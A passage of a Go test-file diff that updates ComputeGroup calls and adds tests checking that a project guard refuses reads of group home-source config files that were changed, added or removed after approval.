 			t.Cleanup(projectguard.Install(nil, nil))
 			GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1247,7 +1796,7 @@ func TestGuardLayersRefusesRemovedGroupAgentConfigFile(t *testing.T) {
 		"snippet.json",
 		`{"model":"x"}`+"\n",
 	)
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1269,7 +1818,7 @@ func TestGuardLayersKeepsUnrelatedSharedGroupFilesReadable(t *testing.T) {
 	)
 	writeGroupFile(t, groupDir, "notes.txt", "group notes\n")
 	writeGroupFile(t, filepath.Join(groupDir, "not-an-agent"), "notes.txt", "other notes\n")
-	projection, err := ComputeGroup(groupDir)
+	projection, err := ComputeGroup(groupDir, "")
 	require.NoError(t, err)
 	t.Cleanup(projectguard.Install(nil, nil))
 	GuardLayers(GroupGuardLayer(groupDir, projection))
@@ -1326,6 +1875,100 @@ func TestGuardLayersPreservesEveryExactFileRoot(t *testing.T) {
 		if _, err := projectguard.ReadFile(path, os.ReadFile); !errors.Is(err, projectguard.ErrNotApproved) {
 			t.Errorf("ReadFile(%s) = %v, want ErrNotApproved under its exact-file root", path, err)
 		}
+	}
+}
+
+func TestGuardLayersVerifiesGroupHomeSourceReads(t *testing.T) {
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, "config.yaml", "home:\n  .rc: {source: rc}\n")
+	source := filepath.Join(groupDir, "rc")
+	writeGroupFile(t, groupDir, "rc", "approved\n")
+	projection, err := ComputeGroup(groupDir, "")
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	data, err := projectguard.ReadFile(source, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "approved\n", string(data))
+
+	require.NoError(t, os.WriteFile(source, []byte("changed\n"), 0o600))
+	_, err = projectguard.ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+func TestGuardLayersRefusesGroupHomeSourceAddedAfterApproval(t *testing.T) {
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, "config.yaml", "home:\n  .rc: {source: rc}\n")
+	projection, err := ComputeGroup(groupDir, "")
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	added := filepath.Join(groupDir, "rc")
+	writeFile(t, added, "planted\n")
+	_, err = projectguard.ReadFile(added, os.ReadFile)
+	require.Error(t, err)
+	require.ErrorIs(t, err, fs.ErrNotExist)
+	require.NoError(t, projectguard.Missing(added))
+	_, err = projectguard.ReadFile(added, os.ReadFile)
+	require.ErrorIs(t, err, fs.ErrNotExist)
+}
+
+func TestGuardLayersRefusesRemovedGroupHomeSource(t *testing.T) {
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, "config.yaml", "home:\n  .rc: {source: rc}\n")
+	source := filepath.Join(groupDir, "rc")
+	writeGroupFile(t, groupDir, "rc", "approved\n")
+	projection, err := ComputeGroup(groupDir, "")
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	require.NoError(t, os.Remove(source))
+	err = projectguard.Missing(source)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+func TestGuardLayersRefusesWorkspaceGroupHomeSourceChange(t *testing.T) {
+	workspaceRoot := t.TempDir()
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	workspaceSource := filepath.Join(workspaceRoot, "ws.sh")
+	writeFile(t, workspaceSource, "approved\n")
+	writeGroupFile(
+		t,
+		groupDir,
+		"config.yaml",
+		"home:\n  .ws: {source: \""+workspaceSource+"\"}\n",
+	)
+	projection, err := ComputeGroup(groupDir, workspaceRoot)
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	_, err = projectguard.ReadFile(workspaceSource, os.ReadFile)
+	require.NoError(t, err)
+
+	writeFile(t, workspaceSource, "changed\n")
+	_, err = projectguard.ReadFile(workspaceSource, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+func TestGuardLayersKeepsUnrelatedSharedGroupFilesReadableWithHome(t *testing.T) {
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, "config.yaml", "home:\n  .rc: {source: rc}\n")
+	writeGroupFile(t, groupDir, "rc", "home source\n")
+	writeGroupFile(t, groupDir, "notes.txt", "group notes\n")
+	writeGroupFile(t, filepath.Join(groupDir, "not-an-agent"), "notes.txt", "other notes\n")
+	projection, err := ComputeGroup(groupDir, "")
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	for _, rel := range []string{"rc", "notes.txt", filepath.Join("not-an-agent", "notes.txt")} {
+		data, err := projectguard.ReadFile(filepath.Join(groupDir, rel), os.ReadFile)
+		require.NoError(t, err)
+		require.NotEmpty(t, data)
 	}
 }
 
